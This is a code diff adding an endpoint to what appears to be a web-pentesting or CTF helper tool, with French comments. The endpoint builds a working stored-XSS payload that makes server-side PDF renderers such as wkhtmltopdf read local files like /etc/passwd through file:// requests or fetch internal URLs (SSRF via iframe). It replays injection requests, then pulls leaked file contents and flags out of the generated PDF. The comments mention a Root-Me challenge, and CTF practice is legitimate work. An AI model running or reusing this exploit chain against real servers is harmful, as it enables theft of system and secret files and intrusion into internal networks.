@@ -8,6 +8,7 @@ from __future__ import annotations
 import html.parser
 import re
 import urllib.parse
+from pathlib import Path
 
 import httpx
 from fastapi import APIRouter, HTTPException
@@ -589,3 +590,123 @@ async def caido_send(body: CaidoSendBody):
     return {"via": "caido", "proxy": caido_integration.get_caido_proxy_url(),
             "status_code": resp.status_code, "elapsed": elapsed,
             "headers": dict(resp.headers), "body_preview": resp.text[:2000]}
+
+
+# ── XSS stockée -> lecture de fichier local / SSRF (wkhtmltopdf & co) ────
+# Technique générale : un champ stocké (profil, nom, signature...) se
+# retrouve injecté SANS échappement dans un document généré côté serveur
+# (export PDF, rapport, badge...) par un moteur qui a accès au réseau/disque
+# local (wkhtmltopdf avec enable-local-file-access, par ex). Le payload
+# s'exécute donc côté SERVEUR au moment du rendu, pas dans le navigateur --
+# vérifié en pratique sur root-me web-serveur "What Side" (lecture de
+# /etc/passwd et du flag via une XHR synchrone vers file://).
+_XSS_FILEREAD_JS = """<div id="xss-pdf-out">no-result</div><script>
+try {{
+  var x = new XMLHttpRequest();
+  x.open("GET", {target_js}, false);
+  x.send(null);
+  document.getElementById("xss-pdf-out").innerText = "STATUS:" + x.status + "|LEN:" + x.responseText.length + "|DATA:" + x.responseText;
+}} catch(e) {{
+  document.getElementById("xss-pdf-out").innerText = "ERR:" + e.message;
+}}
+</script>"""
+
+
+def _build_xss_chain_payload(lfi_path: str | None, ssrf_url: str | None) -> str:
+    import json as _json
+    if lfi_path:
+        target = "file://" + lfi_path if not lfi_path.startswith("file://") else lfi_path
+        return _XSS_FILEREAD_JS.format(target_js=_json.dumps(target))
+    # SSRF vers une URL http(s) : une XHR synchrone cross-origin est souvent
+    # bloquée par le moteur (CORS), alors qu'un <iframe> affiche la page
+    # cible visuellement dans le PDF généré, sans dépendre du JS -- plus
+    # fiable pour ce cas, vérifié avec une cible http://127.0.0.1/ réelle.
+    return f'<iframe src="{ssrf_url}" width="800" height="1000" style="border:2px solid red"></iframe>'
+
+
+class XssChainStep(BaseModel):
+    method: str = "POST"
+    url: str
+    data: str | None = None
+
+
+class XssChainBody(BaseModel):
+    steps: list[XssChainStep]
+    lfi_path: str | None = None   # ex: /etc/passwd, /flag.txt
+    ssrf_url: str | None = None   # ex: http://127.0.0.1/admin
+    via_caido: bool = False
+
+
+@router.post("/xss-chain-read")
+async def xss_chain_read(body: XssChainBody):
+    """Rejoue une suite de requêtes (ex: inscription avec le payload dans un
+    champ de profil, connexion, déclenchement de l'export) en gardant les
+    cookies d'une étape à l'autre, puis analyse la dernière réponse (PDF ou
+    HTML) à la recherche du contenu lu et d'un flag."""
+    if not body.lfi_path and not body.ssrf_url:
+        raise HTTPException(400, "donne lfi_path (lecture d'un fichier local) ou ssrf_url (requête serveur vers une autre cible)")
+    if not body.steps:
+        raise HTTPException(400, "au moins une étape -- ex: inscription avec {XSS_PAYLOAD} dans un champ, puis génération du document")
+    payload = _build_xss_chain_payload(body.lfi_path, body.ssrf_url)
+    # le payload contient &, =, quotes, retours à la ligne -- il doit être
+    # encodé en query-string avant d'atterrir dans une URL ou un corps
+    # x-www-form-urlencoded, sinon il casse les autres champs de la requête
+    # (vérifié : sans ça, "firstname=<script>...&..." tronque le champ au
+    # premier "&" du payload et le script n'est jamais stocké en entier).
+    payload_encoded = urllib.parse.quote_plus(payload)
+
+    results = []
+    last_resp = None
+    async with web_tools.make_client(body.via_caido) as client:
+        for step in body.steps:
+            url = step.url.replace("{XSS_PAYLOAD}", payload_encoded)
+            data = step.data.replace("{XSS_PAYLOAD}", payload_encoded) if step.data else None
+            resp, elapsed, err = await web_tools.send_request(client, url, step.method, data, None, None)
+            results.append({"url": url[:200], "status": resp.status_code if resp else None, "error": err})
+            if resp is not None:
+                last_resp = resp
+
+    if last_resp is None:
+        raise HTTPException(400, "aucune réponse reçue -- vérifie les URLs des étapes")
+
+    raw = last_resp.content
+    content_type = last_resp.headers.get("content-type", "")
+    extracted = None
+    if raw[:4] == b"%PDF" or "pdf" in content_type:
+        import tempfile
+        with tempfile.NamedTemporaryFile(suffix=".pdf", delete=False) as f:
+            f.write(raw)
+            tmp_path = f.name
+        try:
+            if tool_available("pdftotext"):
+                r = run_cmd(["pdftotext", "-layout", tmp_path, "-"], timeout=20)
+                extracted = r.stdout
+        finally:
+            Path(tmp_path).unlink(missing_ok=True)
+    else:
+        extracted = last_resp.text
+
+    extracted = extracted or ""
+    flags = re.findall(r"[A-Za-z0-9_]{2,15}\{[^{}\r\n]{2,160}\}", extracted)
+    xhr_match = re.search(r"STATUS:(-?\d+)\|LEN:(\d+)\|DATA:(.*)", extracted, re.S)
+
+    if flags:
+        verdict = f"Flag trouvé : {flags[0]}"
+    elif xhr_match:
+        status, length, data_read = xhr_match.groups()
+        if status == "0" and int(length) > 0:
+            verdict = f"Lecture réussie ({length} octets) -- regarde file_content/extracted_text."
+        else:
+            verdict = (f"La requête s'est faite (status {status}) mais sans contenu lisible -- "
+                       "chemin inexistant, accès refusé, ou le champ n'est en fait pas injectable.")
+    else:
+        verdict = "Pas de flag ni de résultat de lecture détecté automatiquement -- regarde extracted_text en entier."
+
+    return {
+        "verdict": verdict,
+        "payload_used": payload,
+        "steps": results,
+        "flag_candidates": flags,
+        "file_content": xhr_match.group(3) if xhr_match else None,
+        "extracted_text": extracted[:5000],
+    }
